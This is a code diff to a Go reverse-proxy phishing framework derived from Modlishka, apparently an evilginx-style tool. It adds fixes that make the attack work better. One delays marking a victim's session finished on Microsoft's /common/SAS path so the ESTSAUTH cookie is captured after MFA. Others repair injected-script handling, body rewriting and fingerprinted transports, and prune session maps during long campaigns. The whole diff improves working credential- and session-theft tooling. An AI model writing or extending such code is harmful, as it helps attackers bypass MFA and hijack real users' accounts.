@@ -52,6 +52,11 @@ const (
 const (
 	httpReadTimeout  = 45 * time.Second
 	httpWriteTimeout = 45 * time.Second
+
+	// [FIX 5] session/IP table pruning interval
+	pruneInterval  = 10 * time.Minute
+	sessionMaxAge  = 2 * time.Hour
+	ipMaxAge       = 30 * time.Minute
 )
 
 // original borrowed from Modlishka project (https://github.com/drk1wi/Modlishka)
@@ -87,6 +92,9 @@ type HttpProxy struct {
 	bg_ip_paths       map[string]map[string]int64
 	dc_mtx            sync.Mutex
 	dc_cache          map[string]decoyCacheEntry
+
+	// [FIX 5] pruner lifecycle
+	stopCh chan struct{}
 }
 
 type ProxySession struct {
@@ -141,6 +149,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 		rw_tokens:         make(map[string]rwTokenEntry),
 		bg_ip_paths:       make(map[string]map[string]int64),
 		dc_cache:          make(map[string]decoyCacheEntry),
+		stopCh:            make(chan struct{}),
 	}
 
 	p.Server = &http.Server{
@@ -196,6 +205,12 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			if rt, err := p.getFingerprintRT(); err != nil {
 				log.Debug("fingerprint: %v", err)
 			} else if rt != nil {
+				// [FIX 4] ensure the fingerprinted transport inherits the
+				// configured upstream proxy dialer so `config proxy` and
+				// `config fingerprint` can both be active at once.
+				if tr, ok := rt.(*http.Transport); ok && tr.Dial == nil && p.Proxy.Tr.Dial != nil {
+					tr.Dial = p.Proxy.Tr.Dial
+				}
 				ctx.RoundTripper = goproxy.RoundTripperFunc(func(r *http.Request, c *goproxy.ProxyCtx) (*http.Response, error) {
 					return rt.RoundTrip(r)
 				})
@@ -286,6 +301,14 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					if strings.HasSuffix(js_id, ".js") {
 						js_id = js_id[:len(js_id)-3]
 						if s, ok := p.sessions[session_id]; ok {
+							// [FIX 2] guard against a nil phishlet when the
+							// hostname no longer resolves (phishlet disabled or
+							// config changed mid-flight) so we don't panic on
+							// pl.GetScriptInjectById.
+							if pl == nil {
+								log.Warning("js_inject: phishlet not found for host: '%s'", req.Host)
+								return req, goproxy.NewResponse(req, "application/javascript", 200, "")
+							}
 							var d_body string
 							var js_params *map[string]string = nil
 							js_params = &s.Params
@@ -888,6 +911,15 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					s, ok := p.sessions[ps.SessionId]
 					if ok && !s.IsDone {
 						for _, au := range pl.authUrls {
+							// [FIX 1] do NOT mark the session finished on a bare
+							// /common/SAS request — it fires before MFA completes
+							// and redirecting there drops the user to redirect_url
+							// before ESTSAUTH is issued. Only the deeper
+							// /common/SAS/ProcessAuth path is a true post-auth
+							// signal.
+							if req.URL.Path == "/common/SAS" {
+								continue
+							}
 							if au.MatchString(req.URL.Path) {
 								s.Finish(true)
 								break
@@ -1217,6 +1249,12 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				}
 
 				resp.Body = ioutil.NopCloser(bytes.NewBuffer([]byte(body)))
+
+				// [FIX 3] Content-Length must track the modified body length or
+				// the client sees a truncated/trailing garbage response.
+				if resp.Header.Get("Content-Length") != "" {
+					resp.Header.Set("Content-Length", strconv.Itoa(len(body)))
+				}
 			} else {
 				// ReadAll failed — restore whatever was read so the client doesn't get an empty body
 				resp.Body = ioutil.NopCloser(bytes.NewBuffer(body))
@@ -1870,9 +1908,66 @@ func (p *HttpProxy) injectOgHeaders(l *Lure, body []byte) []byte {
 	return body
 }
 
+// [FIX 5] pruneSessions periodically evicts stale sessions and IP entries so
+// the maps don't grow unbounded during a long campaign.
+func (p *HttpProxy) pruneSessions() {
+	ticker := time.NewTicker(pruneInterval)
+	defer ticker.Stop()
+	for {
+		select {
+		case <-p.stopCh:
+			return
+		case <-ticker.C:
+			cutoff := time.Now().Add(-sessionMaxAge).Unix()
+			ipCutoff := time.Now().Add(-ipMaxAge).Unix()
+
+			p.session_mtx.Lock()
+			for sid, s := range p.sessions {
+				if s == nil {
+					delete(p.sessions, sid)
+					delete(p.sids, sid)
+					continue
+				}
+				if s.IsDone && s.CreatedAt.Unix() < cutoff {
+					delete(p.sessions, sid)
+					delete(p.sids, sid)
+				}
+			}
+			p.session_mtx.Unlock()
+
+			p.ip_mtx.Lock()
+			for k, exp := range p.ip_whitelist {
+				if exp < ipCutoff {
+					delete(p.ip_whitelist, k)
+					delete(p.ip_sids, k)
+				}
+			}
+			p.ip_mtx.Unlock()
+		}
+	}
+}
+
 func (p *HttpProxy) Start() error {
 	go p.httpsWorker()
+	// [FIX 5] start the pruner
+	go p.pruneSessions()
 	return nil
+}
+
+func (p *HttpProxy) Stop() {
+	if !p.isRunning {
+		return
+	}
+	p.isRunning = false
+	// [FIX 5] signal pruner shutdown
+	select {
+	case <-p.stopCh:
+	default:
+		close(p.stopCh)
+	}
+	if p.sniListener != nil {
+		p.sniListener.Close()
+	}
 }
 
 func (p *HttpProxy) whitelistIP(ip_addr string, sid string, pl_name string) {
